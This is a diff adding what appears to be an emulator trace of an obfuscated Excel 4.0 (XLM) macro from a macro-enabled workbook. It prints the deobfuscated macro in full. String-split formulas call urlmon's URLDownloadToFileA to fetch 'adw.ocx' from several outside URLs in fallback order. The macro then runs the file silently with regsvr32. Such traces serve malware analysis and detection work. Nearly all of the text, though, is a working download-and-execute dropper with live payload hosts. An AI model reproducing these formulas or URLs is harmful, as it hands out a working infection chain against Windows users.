@@ -1,0 +1,26 @@
+DOC:document                                     , Load              , opened Excel macro-enabled workbook (.xlsm); container: OPC/OOXML ZIP package
+DOC:document                                     , Load              , XLM workbook loaded; entry point: PFEV!B1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: PFEV!B1
+XLM:B5                                           , FullEvaluation    , FORMULA("e",'С2'!F3)
+XLM:B5                                           , FullEvaluation    , FORMULA("CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""h""&""tt""&""p://w""&""ww.e""&""qu""&""us.c""&""o""&""m/2""&""i8""&""yt/Gh""&""BSz""&""6p""&""eG/"",""..\adw.ocx"",0,0)",B7)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://www.equus.com/2i8yt/GhBSz6peG/","..\adw.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:B5                                           , FullEvaluation    , FORMULA("IF(UDYQ1<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""h""&""ttp""&""://af""&""im""&""erm""&""er.c""&""om""&"".tr/t""&""em""&""a/9wo""&""Gfu""&""H3IPfN""&""q""&""mh""&""C/"",""..\adw.ocx"",0,0))",B9)
+XLM:B5                                           , FullEvaluation    , FORMULA("IF(UDYQ2<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""h""&""t""&""tp://ag""&""enc""&""iades""&""arro""&""llori""&""v""&""era.c""&""o""&""m.uy/w""&""p-a""&""d""&""mi""&""n/I8I""&""cji7q""&""qkL""&""MC""&""a0""&""K5/"",""..\adw.ocx"",0,0))",B11)
+XLM:B5                                           , FullEvaluation    , FORMULA("IF(UDYQ3<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""ht""&""tp""&""s://co""&""mput""&""erc""&""oll""&""egi""&""at""&""e.c""&""o""&""m.p""&""k/lm""&""s.com""&""pute""&""rcolle""&""gia""&""te.c""&""o""&""m.p""&""k/9u""&""2Y""&""YQ""&""EK""&""Kr/"",""..\adw.ocx"",0,0))",B13)
+XLM:B5                                           , FullEvaluation    , FORMULA("IF(UDYQ4<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""ht""&""t""&""p://b""&""ouse""&""b""&""re.es/w""&""ordpr""&""ess_bo/kpK""&""K""&""EIl/"",""..\adw.ocx"",0,0))",B15)
+XLM:B5                                           , FullEvaluation    , FORMULA("IF(UDYQ5<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""h""&""tt""&""p://c""&""oo""&""ki""&""ng""&""st""&""ud""&""io.c""&""o.i""&""l/jo""&""in/N""&""bvV""&""Ms""&""J/"",""..\adw.ocx"",0,0))",B17)
+XLM:B5                                           , FullEvaluation    , FORMULA("IF(UDYQ6<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""h""&""tt""&""p://djho""&""st.n""&""l/ra""&""di""&""o/VU""&""Iq8x""&""jsH""&""UG""&""Z""&""xJ/"",""..\adw.ocx"",0,0))",B19)
+XLM:B5                                           , FullEvaluation    , FORMULA("IF(UDYQ7<0, CLOSE(0),)",B21)
+XLM:B5                                           , FullEvaluation    , FORMULA("EXEC(""C:\Windows\SysWow64\regsvr32.exe -s ..\adw.ocx"")",B23)
+XLM:B5                                           , FullEvaluation    , FORMULA("RETURN()",B31)
+XLM:B5                                           , FullEvaluation    , false
+XLM:B7                                           , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"http://www.equus.com/2i8yt/GhBSz6peG/","..\adw.ocx",0,0)
+XLM:B9                                           , FullEvaluation    , IF(UDYQ1<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"h"&"ttp"&"://af"&"im"&"erm"&"er.c"&"om"&".tr/t"&"em"&"a/9wo"&"Gfu"&"H3IPfN"&"q"&"mh"&"C/","..\adw.ocx",0,0))
+XLM:B11                                          , FullEvaluation    , IF(UDYQ2<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"h"&"t"&"tp://ag"&"enc"&"iades"&"arro"&"llori"&"v"&"era.c"&"o"&"m.uy/w"&"p-a"&"d"&"mi"&"n/I8I"&"cji7q"&"qkL"&"MC"&"a0"&"K5/","..\adw.ocx",0,0))
+XLM:B13                                          , FullEvaluation    , IF(UDYQ3<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"ht"&"tp"&"s://co"&"mput"&"erc"&"oll"&"egi"&"at"&"e.c"&"o"&"m.p"&"k/lm"&"s.com"&"pute"&"rcolle"&"gia"&"te.c"&"o"&"m.p"&"k/9u"&"2Y"&"YQ"&"EK"&"Kr/","..\adw.ocx",0,0))
+XLM:B15                                          , FullEvaluation    , IF(UDYQ4<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"ht"&"t"&"p://b"&"ouse"&"b"&"re.es/w"&"ordpr"&"ess_bo/kpK"&"K"&"EIl/","..\adw.ocx",0,0))
+XLM:B17                                          , FullEvaluation    , IF(UDYQ5<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"h"&"tt"&"p://c"&"oo"&"ki"&"ng"&"st"&"ud"&"io.c"&"o.i"&"l/jo"&"in/N"&"bvV"&"Ms"&"J/","..\adw.ocx",0,0))
+XLM:B19                                          , FullEvaluation    , IF(UDYQ6<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"h"&"tt"&"p://djho"&"st.n"&"l/ra"&"di"&"o/VU"&"Iq8x"&"jsH"&"UG"&"Z"&"xJ/","..\adw.ocx",0,0))
+XLM:B21                                          , FullEvaluation    , IF(UDYQ7<0,CLOSE(0),)
+XLM:B23                                          , HostAction        , EXEC("C:\Windows\SysWow64\regsvr32.exe -s ..\adw.ocx")
+XLM:B31                                          , FullEvaluation    , RETURN()
